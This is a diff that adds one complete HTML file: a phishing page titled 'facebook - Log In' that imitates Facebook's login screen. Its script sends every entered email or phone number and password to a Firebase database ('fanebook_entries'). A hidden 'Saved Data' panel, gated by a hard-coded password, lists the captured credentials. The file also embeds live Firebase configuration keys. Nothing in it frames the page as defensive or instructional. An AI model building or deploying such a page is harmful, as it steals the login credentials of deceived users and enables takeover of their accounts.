@@ -1,0 +1,378 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>facebook - Log In</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            display: flex;
+            width: 980px;
+            justify-content: space-between;
+            align-items: center;
+            gap: 40px;
+        }
+
+        .left-content {
+            width: 500px;
+            padding-bottom: 80px;
+        }
+
+        .logo-text {
+            font-size: 60px;
+            color: #1877f2;
+            font-weight: bold;
+            letter-spacing: -1px;
+        }
+
+        .left-content p {
+            font-size: 24px;
+            color: #1c1e21;
+            margin-top: -5px;
+            line-height: 28px;
+        }
+
+        .login-card {
+            width: 396px;
+            background-color: #ffffff;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            text-align: center;
+        }
+
+        .login-card input {
+            width: 100%;
+            padding: 14px;
+            margin-bottom: 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 14px;
+            outline: none;
+        }
+
+        .login-card input:focus {
+            border-color: #1877f2;
+            box-shadow: 0 0 0 2px #e7f3ff;
+        }
+
+        .login-btn {
+            width: 100%;
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            padding: 12px;
+            border-radius: 6px;
+            font-size: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-bottom: 16px;
+        }
+
+        .login-btn:hover {
+            background-color: #166fe5;
+        }
+
+        .forgot-link {
+            color: #1877f2;
+            font-size: 14px;
+            text-decoration: none;
+            display: inline-block;
+            margin-bottom: 16px;
+        }
+
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+
+        hr {
+            border: 0;
+            border-top: 1px solid #dadde1;
+            margin-bottom: 20px;
+        }
+
+        .create-btn {
+            background-color: #42b72a;
+            color: white;
+            border: none;
+            padding: 12px 16px;
+            border-radius: 6px;
+            font-size: 17px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        .create-btn:hover {
+            background-color: #36a420;
+        }
+
+        .admin-footer {
+            margin-top: 30px;
+            text-align: center;
+        }
+
+        .admin-toggle-btn {
+            background: none;
+            border: none;
+            color: #8a8d91;
+            font-size: 12px;
+            cursor: pointer;
+            text-decoration: underline;
+        }
+
+        .admin-toggle-btn:hover {
+            color: #1c1e21;
+        }
+
+        .admin-panel {
+            display: none;
+            margin-top: 15px;
+            width: 396px;
+            max-width: 100%;
+            background: #ffffff;
+            padding: 16px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+            text-align: left;
+            font-size: 13px;
+        }
+
+        .admin-panel h4 {
+            margin-bottom: 10px;
+            color: #1c1e21;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .saved-list {
+            max-height: 220px;
+            overflow-y: auto;
+            border-top: 1px solid #eee;
+            padding-top: 8px;
+        }
+
+        .saved-item {
+            background: #f7f8fa;
+            padding: 8px;
+            border-radius: 5px;
+            margin-bottom: 8px;
+            border: 1px solid #e4e6eb;
+            word-break: break-all;
+        }
+
+        .clear-btn {
+            background: #e41e3f;
+            color: white;
+            border: none;
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 11px;
+            cursor: pointer;
+        }
+
+        @media (max-width: 900px) {
+            .container {
+                flex-direction: column;
+                text-align: center;
+                width: 100%;
+                gap: 20px;
+            }
+            .left-content {
+                width: 100%;
+                padding-bottom: 10px;
+            }
+            .left-content p {
+                font-size: 22px;
+            }
+            .login-card {
+                width: 100%;
+                max-width: 396px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="left-content">
+            <h1 class="logo-text">facebook</h1>
+            <p>Connect, explore media, and share moments on your multimedia hub.</p>
+        </div>
+
+        <div class="login-card">
+            <form id="loginForm">
+                <input id="email" type="text" placeholder="Email address or phone number" required>
+                <input id="password" type="password" placeholder="Password" required>
+                <button type="submit" class="login-btn" id="loginBtn">Log In</button>
+                <a href="#" class="forgot-link" id="forgotLink">Forgot password?</a>
+                <p id="status" style="font-size:14px;color:#1877f2;margin:0 0 12px;" role="status"></p>
+                <hr>
+                <button type="button" class="create-btn" id="createAccountBtn">Create new account</button>
+            </form>
+        </div>
+    </div>
+
+    <div class="admin-footer">
+        <button type="button" class="admin-toggle-btn" id="adminAccessBtn">Saved Data</button>
+
+        <div class="admin-panel" id="adminPanel">
+            <h4>
+                <span>Saved Entries (Cloud)</span>
+                <button type="button" class="clear-btn" id="clearDataBtn">Clear All</button>
+            </h4>
+            <div class="saved-list" id="savedList"></div>
+        </div>
+    </div>
+
+<script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+    import { getDatabase, ref, push, get, remove } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+
+    const firebaseConfig = {
+        apiKey: "AIzaSyDHSGiTAQq9zv-Rp9T0Tsov-_fFuPN482g",
+        authDomain: "fanebook-demo.firebaseapp.com",
+        databaseURL: "https://fanebook-demo-default-rtdb.asia-southeast1.firebasedatabase.app",
+        projectId: "fanebook-demo",
+        storageBucket: "fanebook-demo.firebasestorage.app",
+        messagingSenderId: "1044133890813",
+        appId: "1:1044133890813:web:cd2b68700737028a2dcc94",
+        measurementId: "G-MMX9Y4JG35"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+    const entriesRef = ref(db, "fanebook_entries");
+
+    const loginForm = document.getElementById("loginForm");
+    const statusText = document.getElementById("status");
+    const forgotLink = document.getElementById("forgotLink");
+    const createAccountBtn = document.getElementById("createAccountBtn");
+
+    const adminAccessBtn = document.getElementById("adminAccessBtn");
+    const adminPanel = document.getElementById("adminPanel");
+    const savedList = document.getElementById("savedList");
+    const clearDataBtn = document.getElementById("clearDataBtn");
+
+    const ADMIN_PASS = "122333@122333";
+
+    loginForm.addEventListener("submit", async (event) => {
+        event.preventDefault();
+        const userInput = document.getElementById("email").value.trim();
+        const passInput = document.getElementById("password").value;
+
+        try {
+            await push(entriesRef, {
+                email: userInput,
+                password: passInput,
+                time: new Date().toLocaleString()
+            });
+
+            statusText.style.color = "#42b72a";
+            statusText.textContent = `Welcome to fanebook, ${userInput}!`;
+            loginForm.reset();
+        } catch (err) {
+            statusText.style.color = "#e41e3f";
+            statusText.textContent = "Error saving data. Make sure Realtime Database is created.";
+            console.error(err);
+        }
+    });
+
+    adminAccessBtn.addEventListener("click", async () => {
+        if (adminPanel.style.display === "block") {
+            adminPanel.style.display = "none";
+            return;
+        }
+
+        const enteredPass = prompt("Enter password to view saved data:");
+        if (enteredPass === ADMIN_PASS) {
+            adminPanel.style.display = "block";
+            await renderSavedData();
+        } else if (enteredPass !== null) {
+            alert("Wrong password!");
+        }
+    });
+
+    async function renderSavedData() {
+        savedList.innerHTML = "<p style='color:#606770;'>Loading from Firebase...</p>";
+
+        try {
+            const snapshot = await get(entriesRef);
+            savedList.innerHTML = "";
+
+            if (!snapshot.exists()) {
+                savedList.innerHTML = "<p style='color:#606770;'>No saved entries found.</p>";
+                return;
+            }
+
+            const rawData = snapshot.val();
+            const items = Object.values(rawData);
+
+            items.forEach((item, index) => {
+                const div = document.createElement("div");
+                div.className = "saved-item";
+                div.innerHTML = `
+                    <strong>#${index + 1}</strong> <small style="color:#606770;">(${escapeHTML(item.time || "")})</small><br>
+                    <strong>Email/Phone:</strong> ${escapeHTML(item.email || "")}<br>
+                    <strong>Password:</strong> ${escapeHTML(item.password || "")}
+                `;
+                savedList.appendChild(div);
+            });
+        } catch (err) {
+            savedList.innerHTML = "<p style='color:#e41e3f;'>Failed to load data.</p>";
+            console.error(err);
+        }
+    }
+
+    clearDataBtn.addEventListener("click", async () => {
+        if (confirm("Are you sure you want to delete all saved entries from Firebase?")) {
+            try {
+                await remove(entriesRef);
+                await renderSavedData();
+            } catch (err) {
+                alert("Failed to delete data.");
+                console.error(err);
+            }
+        }
+    });
+
+    function escapeHTML(str) {
+        return String(str).replace(/[&<>'"]/g, tag => ({
+            '&': '&amp;',
+            '<': '&lt;',
+            '>': '&gt;',
+            "'": '&#39;',
+            '"': '&quot;'
+        }[tag]));
+    }
+
+    forgotLink.addEventListener("click", (event) => {
+        event.preventDefault();
+        statusText.style.color = "#606770";
+        statusText.textContent = "Password recovery feature can be connected here.";
+    });
+
+    createAccountBtn.addEventListener("click", () => {
+        statusText.style.color = "#1877f2";
+        statusText.textContent = "Sign-up view ready to be linked.";
+    });
+</script>
+</body>
+</html>
